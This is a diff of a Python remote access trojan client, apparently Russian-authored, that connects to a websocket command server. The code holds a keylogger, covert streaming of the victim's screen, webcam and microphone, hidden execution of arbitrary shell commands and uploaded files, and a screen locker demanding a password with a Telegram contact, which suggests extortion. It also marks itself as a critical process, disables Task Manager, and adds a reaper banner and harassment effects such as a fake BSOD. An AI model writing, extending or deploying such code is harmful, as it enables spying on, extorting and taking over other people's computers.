@@ -33,6 +33,7 @@ try:
 except ImportError:
     HAVE_PIL = False
 
+# --- КОНФИГ ---
 CFG_B64 = "CFG_B64"
 CFG_KEY = "CFG_KEY"
 
@@ -50,6 +51,7 @@ SERVER_WS = cfg.get("server", "").strip().rstrip("/")
 CLIENT_TOKEN = cfg.get("token", "")
 CLIENT_ID = cfg.get("client_id", socket.gethostname().replace(" ", "_").lower())
 
+# --- СОСТОЯНИЕ ---
 ws_conn = None
 ws_loop = None
 ws_lock = threading.Lock()
@@ -62,7 +64,9 @@ _cam_stop_event = threading.Event()
 _kl_running = False
 _kl_hook = None
 _kl_buffer = collections.deque(maxlen=5000)
+_locker_window = None
 
+# --- ОТПРАВКА ---
 def _ensure_sender():
     if not hasattr(_ensure_sender, "thread") or not _ensure_sender.thread.is_alive():
         t = threading.Thread(target=_sender_loop, daemon=True)
@@ -75,15 +79,19 @@ def _sender_loop():
         except queue.Empty: continue
         with ws_lock:
             conn, loop = ws_conn, ws_loop
-        if not conn or not loop or not loop.is_running(): continue
-        try: asyncio.run_coroutine_threadsafe(conn.send(payload), loop)
-        except: pass
+        if not conn or not loop or not loop.is_running(): 
+            continue
+        try:
+            asyncio.run_coroutine_threadsafe(conn.send(payload), loop)
+        except Exception:
+            pass
 
 def send_ws_json(payload):
     _ensure_sender()
     try: data = json.dumps(payload, ensure_ascii=False)
     except: return
-    try: _send_queue.put_nowait(("txt", data))
+    try: 
+        _send_queue.put_nowait(("txt", data))
     except queue.Full:
         for _ in range(50):
             try: _send_queue.get_nowait()
@@ -100,6 +108,7 @@ def send_ws_bin_direct(payload):
         return True
     except: return False
 
+# --- ЭФФЕКТЫ ---
 def effect_shake(duration=5):
     if sys.platform != "win32": return
     def _shake():
@@ -160,6 +169,7 @@ def effect_bsod(duration=5):
         except: pass
     threading.Thread(target=_show, daemon=True).start()
 
+# --- СКРИМЕР ---
 def run_screamer():
     if not HAVE_TK: return
     def _show():
@@ -176,6 +186,30 @@ def run_screamer():
             root.mainloop()
         except: pass
     threading.Thread(target=_show, daemon=True).start()
+
+# --- ВИНЛОКЕР С КОСОЙ ---
+REAPER_ASCII = """
+           ;::::;
+           ;::::; :;
+         ;:::::'   :;
+        ;:::::;     ;.
+       ,:::::'       ;           OOO\\
+       ::::::;       ;          OOOOO\\
+       ;:::::;       ;         OOOOOOOO
+      ,;::::::;     ;'         / OOOOOOO
+    ;:::::::::`. ,,,;.        /  / DOOOOOO
+  .';:::::::::::::::::;,     /  /     DOOOO
+,::::::;::::::;;;;::::;,   /  /        DOOO
+;`::::::`'::::::;;;::::: ,#/  /          DOOO
+:`:::::::`;::::::;;::: ;::#  /            DOOO
+::`:::::::`;:::::::: ;::::# /              DOO
+`:`:::::::`;:::::: ;::::::#/               DOO
+:::`:::::::`;; ;:::::::::##                OO
+::::`:::::::`;::::::::;:::#                OO
+`:::::`::::::::::::;'`:;::#                O
+  `:::::`::::::::;' /  / `:#
+   ::::::`:::::;'  /  /   `#
+"""
 
 def run_locker(password, text, tg_contact):
     global _locker_window
@@ -252,6 +286,7 @@ def unlock_locker():
         except: pass
         _locker_window = None
 
+# --- ЗАЩИТА ---
 def make_critical():
     if sys.platform != "win32": return
     try:
@@ -286,6 +321,7 @@ def kill_rat():
     except: pass
     os._exit(0)
 
+# --- СИСТЕМА ---
 def sys_info(cmd):
     if not psutil:
         send_ws_json({"type": "log", "text": "pip install psutil"})
@@ -324,6 +360,7 @@ def run_file_b64(filename, b64data):
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[FILE] ошибка: {e}"})
 
+# --- КЕЙЛОГГЕР ---
 def start_keylogger():
     global _kl_running, _kl_hook
     if keyboard is None:
@@ -373,6 +410,7 @@ def kl_flush_worker():
 
 threading.Thread(target=kl_flush_worker, daemon=True).start()
 
+# --- СТРИМИНГ ---
 def stream_screen(fps=30, quality=80, maxw=1280):
     if not cv2 or not np: return
     try: import mss
@@ -392,7 +430,6 @@ def stream_screen(fps=30, quality=80, maxw=1280):
                     img = cv2.resize(img, (maxw, int(img.shape[0] * r)), interpolation=cv2.INTER_AREA)
                 
                 ok, buf = cv2.imencode(".jpg", img, [int(cv2.IMWRITE_JPEG_QUALITY), quality])
-                
                 if ok:
                     send_ws_bin_direct(b"SCREEN:" + buf.tobytes())
                 
@@ -408,7 +445,6 @@ def stream_webcam():
     cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
     if not cap.isOpened():
         cap = cv2.VideoCapture(0)
-        
     if not cap.isOpened(): return
 
     cap.set(cv2.CAP_PROP_FRAME_WIDTH, 480)
@@ -432,7 +468,6 @@ def stream_webcam():
 
 def stream_mic():
     if sd is None: return
-    
     _mic_stop_event.clear()
     
     def callback(indata, frames, time_info, status):
@@ -447,16 +482,16 @@ def stream_mic():
                             callback=callback, blocksize=1024, latency='low'):
             while not _mic_stop_event.is_set():
                 time.sleep(0.1)
-    except Exception as e:
-        pass
+    except: pass
 
+# --- КОМАНДЫ ---
 def _run_cmd_shell(cmd):
     try:
         flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
         full = f'chcp 65001>nul & {cmd}'
         r = subprocess.check_output(full, shell=True, stderr=subprocess.STDOUT, timeout=15, creationflags=flags)
         send_ws_json({"type": "log", "text": r.decode("utf-8", errors="replace")})
-    except Exception: pass
+    except: pass
 
 def handle_command(cmd):
     parts = cmd.split(" ", 1)
@@ -468,49 +503,37 @@ def handle_command(cmd):
         fps = int(p[0]) if len(p) > 0 and p[0].isdigit() else 30
         qual = int(p[1]) if len(p) > 1 and p[1].isdigit() else 80
         maxw = int(p[2]) if len(p) > 2 and p[2].isdigit() else 1280
-        
         _stream_stop_event.set()
         time.sleep(0.2)
         threading.Thread(target=stream_screen, args=(fps, qual, maxw), daemon=True).start()
-        
-    elif name == "stop_stream":
-        _stream_stop_event.set()
-        
+    elif name == "stop_stream": _stream_stop_event.set()
     elif name == "start_mic":
         _mic_stop_event.set()
         time.sleep(0.2)
         threading.Thread(target=stream_mic, daemon=True).start()
-        
-    elif name == "stop_mic":
-        _mic_stop_event.set()
-        
+    elif name == "stop_mic": _mic_stop_event.set()
     elif name == "webcam_on":
         _cam_stop_event.set()
         time.sleep(0.2)
         threading.Thread(target=stream_webcam, daemon=True).start()
-        
-    elif name == "webcam_off":
-        _cam_stop_event.set()
+    elif name == "webcam_off": _cam_stop_event.set()
 
     elif name == "effect_shake": effect_shake(int(args) if args.isdigit() else 5)
     elif name == "effect_invert": effect_invert(int(args) if args.isdigit() else 5)
     elif name == "effect_monitor": effect_monitor_off(int(args) if args.isdigit() else 5)
     elif name == "bsod": effect_bsod(int(args) if args.isdigit() else 5)
     elif name == "prank_screamer": run_screamer()
-
     elif name == "open_url":
         url = args.strip()
         if not url.startswith(("http://", "https://")): url = "https://" + url
         webbrowser.open(url)
-
     elif name == "lock_pc":
         seg = args.split("|||", 2)
         pwd = seg[0].strip() if len(seg) > 0 else "123"
         txt = seg[1] if len(seg) > 1 else "Заблокировано"
         tg = seg[2] if len(seg) > 2 else "@contact"
         threading.Thread(target=run_locker, args=(pwd, txt, tg), daemon=True).start()
-    elif name == "unlock_pc":
-        unlock_locker()
+    elif name == "unlock_pc": unlock_locker()
 
     elif name == "make_critical": make_critical()
     elif name == "disable_taskmgr": disable_taskmgr()
@@ -531,10 +554,10 @@ def handle_command(cmd):
         if "|||" in args:
             filename, b64 = args.split("|||", 1)
             threading.Thread(target=run_file_b64, args=(filename, b64), daemon=True).start()
-
     else:
         threading.Thread(target=_run_cmd_shell, args=(cmd,), daemon=True).start()
 
+# --- СОЕДИНЕНИЕ ---
 async def connect():
     global ws_conn, ws_loop
     ws_loop = asyncio.get_running_loop()
@@ -545,8 +568,7 @@ async def connect():
             async with websockets.connect(url, max_size=200 * 1024 * 1024, ssl=ssl_ctx, ping_interval=20, ping_timeout=20, close_timeout=5, compression=None) as ws:
                 try:
                     sock = ws.transport.get_extra_info('socket')
-                    if sock:
-                        sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
+                    if sock: sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
                 except: pass
                 ws_conn = ws
                 send_ws_json({"type": "log", "text": f"[AGENT] подключён как {CLIENT_ID}"})
